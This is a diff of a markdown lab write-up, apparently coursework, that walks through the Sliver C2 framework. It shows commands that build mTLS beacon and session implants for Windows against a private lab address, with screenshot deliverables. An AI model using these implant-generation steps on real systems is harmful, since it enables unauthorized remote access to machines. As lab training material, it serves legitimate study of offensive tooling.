@@ -28,4 +28,16 @@ profiles new beacon --mtls 192.168.56.50 --format exe --seconds 5 --jitter 3 --o
   * windows-beacon: the name used for this profile (it could be anything of your choice)
 ### Deliverable 2.1
 * ![{605F3FA5-F917-456D-A452-AC8B1B00EED1}](https://github.com/user-attachments/assets/2fc4abc0-6f7f-46ec-9ea6-9427b41f3af0)
+### Generating Implants & Starting a Web Server
+```
+profiles generate --save ~/Public/imp1.exe windows-session
+```
+* ![{CD4E6657-0EFA-43E6-B071-8E27630FF4DB}](https://github.com/user-attachments/assets/a952da7b-0f40-4f16-9ce9-db8a15b0d8cb)
+```
+profiles generate --save ~/Public/beacon1.exe windows-beacon
+```
+* ![{D65C92ED-9B1B-467E-95B8-7F57902B3396}](https://github.com/user-attachments/assets/e1bbed77-167d-43f4-8140-10c740c1cc92)
+### Deliverable 2.2
+* ![{38D0AF31-7740-4C25-8143-0600289E1D72}](https://github.com/user-attachments/assets/a1d2f6f9-73d5-4620-84b3-bbbf81c5d62d)
+
 
